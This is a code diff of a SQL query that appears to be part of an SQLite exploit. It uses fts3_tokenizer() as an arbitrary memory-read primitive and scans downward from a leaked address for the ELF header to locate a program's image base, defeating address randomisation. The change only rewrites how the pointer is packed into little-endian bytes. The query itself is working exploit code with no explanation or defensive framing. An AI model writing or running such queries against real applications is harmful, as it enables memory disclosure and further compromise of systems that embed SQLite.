@@ -46,22 +46,31 @@ FROM (
 
         UNION ALL
 
-        SELECT u64_leak, (image_base - 4096), 0,
-        CASE 
-            WHEN (
-                SELECT hex(fts3_tokenizer('simple', unhex(
-                    substr(printf('%016x', (image_base - 4096)), 15, 2) ||
-                    substr(printf('%016x', (image_base - 4096)), 13, 2) ||
-                    substr(printf('%016x', (image_base - 4096)), 11, 2) ||
-                    substr(printf('%016x', (image_base - 4096)), 8, 2) ||
-                    substr(printf('%016x', (image_base - 4096)), 7, 2) ||
-                    substr(printf('%016x', (image_base - 4096)), 5, 2) ||
-                    substr(printf('%016x', (image_base - 4096)), 3, 2) ||
-                    substr(printf('%016x', (image_base - 4096)), 1, 2)
-                ))) 
-            ) LIKE '7F454C46%' THEN 1 
-            ELSE 0 
-        END, iter -- the one difference
+        SELECT 
+            u64_leak, 
+            image_base - 4096, 
+            0,
+        CASE WHEN (
+            WITH RECURSIVE pack(i, n, result) AS (
+                SELECT 0, memory_scanner.image_base - 4096, X''
+
+                UNION ALL
+
+                SELECT i + 1, n >> 8,
+                    CAST(result || CASE
+                      WHEN (n & 255) < 128
+                        THEN CAST(char(n & 255) AS BLOB)
+                      ELSE substr(
+                        X'808182838485868788898A8B8C8D8E8F909192939495969798999A9B9C9D9E9FA0A1A2A3A4A5A6A7A8A9AAABACADAEAFB0B1B2B3B4B5B6B7B8B9BABBBCBDBEBFC0C1C2C3C4C5C6C7C8C9CACBCCCDCECFD0D1D2D3D4D5D6D7D8D9DADBDCDDDEDFE0E1E2E3E4E5E6E7E8E9EAEBECEDEEEFF0F1F2F3F4F5F6F7F8F9FAFBFCFDFEFF',
+                        (n & 255) - 127, 1
+                      )
+                    END AS BLOB)
+                FROM pack
+                WHERE i < 8
+            )
+            SELECT hex(fts3_tokenizer('simple', result)) FROM pack WHERE i = 8
+        ) LIKE '7F454C46%' THEN 1 ELSE 0 END, 
+        iter -- the one difference
         FROM memory_scanner
         WHERE magic = 0 AND image_base > (u64_leak - 20971529)
     )
